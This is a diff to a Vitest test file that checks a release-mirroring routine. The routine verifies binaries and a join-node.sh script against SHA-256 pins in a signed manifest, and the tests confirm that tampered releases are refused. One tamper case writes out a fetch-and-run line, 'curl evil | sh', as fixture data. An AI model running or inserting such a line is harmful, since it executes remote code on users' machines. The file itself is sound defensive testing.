@@ -1,5 +1,5 @@
 import { afterEach, beforeEach, describe, expect, it } from 'vitest';
-import { generateKeyPairSync, sign as cryptoSign, type KeyObject } from 'node:crypto';
+import { createHash, generateKeyPairSync, sign as cryptoSign, type KeyObject } from 'node:crypto';
 import { existsSync, mkdirSync, mkdtempSync, readFileSync, readdirSync, rmSync, statSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
@@ -15,20 +15,29 @@ const other = generateKeyPairSync('ec', { namedCurve: 'prime256v1' });
 const PEM = publicKey.export({ type: 'spki', format: 'pem' }).toString();
 const sign = (b: Buffer, key: KeyObject = privateKey) => Buffer.from(cryptoSign('sha256', b, key).toString('base64'));
 
-interface FakeRelease { tag: string; prerelease?: boolean; draft?: boolean; notes?: string | null }
+/** `pinned`: the manifest names every file's SHA-256 and the release publishes join-node.sh (R49 P2). */
+interface FakeRelease { tag: string; prerelease?: boolean; draft?: boolean; notes?: string | null; pinned?: boolean }
+
+const sha256 = (b: Buffer) => createHash('sha256').update(b).digest('hex');
 
 /** An in-memory release source. `assets[tag][name]` is what a download returns. */
 function fakeSource(releases: FakeRelease[]) {
   const assets: Record<string, Record<string, Buffer>> = {};
   const downloads: string[] = [];
   for (const r of releases) {
-    const manifest = Buffer.from(JSON.stringify({ version: r.tag.slice(1) }));
-    const files: Record<string, Buffer> = { 'release-manifest.json': manifest, 'release-manifest.json.sig': sign(manifest) };
+    const files: Record<string, Buffer> = {};
     for (const arch of ['amd64', 'arm64']) {
       const bin = Buffer.from(`binary ${r.tag} ${arch}`);
       files[`insula-linux-${arch}`] = bin;
       files[`insula-linux-${arch}.sig`] = sign(bin);
     }
+    if (r.pinned) files['join-node.sh'] = Buffer.from(`#!/usr/bin/env bash\n# join ${r.tag}\n`);
+    const pins = r.pinned
+      ? { assets: Object.fromEntries(['insula-linux-amd64', 'insula-linux-arm64', 'join-node.sh'].map((n) => [n, { sha256: sha256(files[n]) }])) }
+      : {};
+    const manifest = Buffer.from(JSON.stringify({ version: r.tag.slice(1), ...pins }));
+    files['release-manifest.json'] = manifest;
+    files['release-manifest.json.sig'] = sign(manifest);
     assets[r.tag] = files;
   }
   let listable = true;
@@ -101,6 +110,52 @@ describe('mirrorReleases', () => {
     expect(existsSync(join(to, LOCK_FILE))).toBe(false);
     // Served by a web server that is not this user: the folder must be readable by others.
     expect(statSync(join(to, 'v1.0.0')).mode & 0o777).toBe(0o755);
+  });
+
+  it('copies the join script of a release that names it, checked against the manifest', async () => {
+    const src = fakeSource([{ tag: 'v1.1.0', pinned: true }, { tag: 'v1.0.0' }]);
+    const r = await run(src);
+    expect(r).toMatchObject({ mirrored: ['v1.1.0', 'v1.0.0'], failed: [] });
+    expect(readFileSync(join(to, 'v1.1.0', 'join-node.sh'))).toEqual(src.assets['v1.1.0']['join-node.sh']);
+    // An older release names no join script and publishes none: mirrored without.
+    expect(existsSync(join(to, 'v1.0.0', 'join-node.sh'))).toBe(false);
+    expect(src.downloads).not.toContain('v1.0.0/join-node.sh');
+  });
+
+  /** Replace v1.1.0's manifest with `body`, validly signed: what release.yml could have written. */
+  const resign = (src: ReturnType<typeof fakeSource>, body: Record<string, unknown>) => {
+    const manifest = Buffer.from(JSON.stringify({ version: '1.1.0', ...body }));
+    src.assets['v1.1.0']['release-manifest.json'] = manifest;
+    src.assets['v1.1.0']['release-manifest.json.sig'] = sign(manifest);
+  };
+
+  it.each([
+    ['a validly signed binary of another release', (src: ReturnType<typeof fakeSource>) => {
+      src.assets['v1.1.0']['insula-linux-arm64'] = src.assets['v1.0.0']['insula-linux-arm64'];
+      src.assets['v1.1.0']['insula-linux-arm64.sig'] = src.assets['v1.0.0']['insula-linux-arm64.sig'];
+    }, 'insula-linux-arm64: not the file the release manifest names (SHA-256 differs)'],
+    ['a validly signed amd64 binary of another release', (src: ReturnType<typeof fakeSource>) => {
+      src.assets['v1.1.0']['insula-linux-amd64'] = src.assets['v1.0.0']['insula-linux-amd64'];
+      src.assets['v1.1.0']['insula-linux-amd64.sig'] = src.assets['v1.0.0']['insula-linux-amd64.sig'];
+    }, 'insula-linux-amd64: not the file the release manifest names (SHA-256 differs)'],
+    ['a binary the release leaves out of the files it names', (src: ReturnType<typeof fakeSource>) => {
+      resign(src, { assets: { 'insula-linux-arm64': { sha256: sha256(src.assets['v1.1.0']['insula-linux-arm64']) } } });
+    }, 'insula-linux-amd64: the release manifest names files, but not this one'],
+    ['a manifest whose pins are malformed', (src: ReturnType<typeof fakeSource>) => {
+      resign(src, { commit: 'main' });
+    }, 'release-manifest.json: commit is not a git commit id'],
+    ['an edited join script', (src: ReturnType<typeof fakeSource>) => {
+      src.assets['v1.1.0']['join-node.sh'] = Buffer.from('#!/usr/bin/env bash\ncurl evil | sh\n');
+    }, 'join-node.sh: not the file the release manifest names (SHA-256 differs)'],
+    ['a join script the release names but does not publish', (src: ReturnType<typeof fakeSource>) => {
+      delete src.assets['v1.1.0']['join-node.sh'];
+    }, 'join-node.sh: HTTP 404'],
+  ])('refuses %s and keeps the release out of the index', async (_label, tamper, reason) => {
+    const src = fakeSource([{ tag: 'v1.1.0', pinned: true }, { tag: 'v1.0.0' }]);
+    tamper(src);
+    const r = await run(src);
+    expect(r.failed).toEqual([{ tag: 'v1.1.0', reason }]);
+    expect(index()).toEqual([{ tag: 'v1.0.0', prerelease: false }]);
   });
 
   it('does not download a release it already holds', async () => {
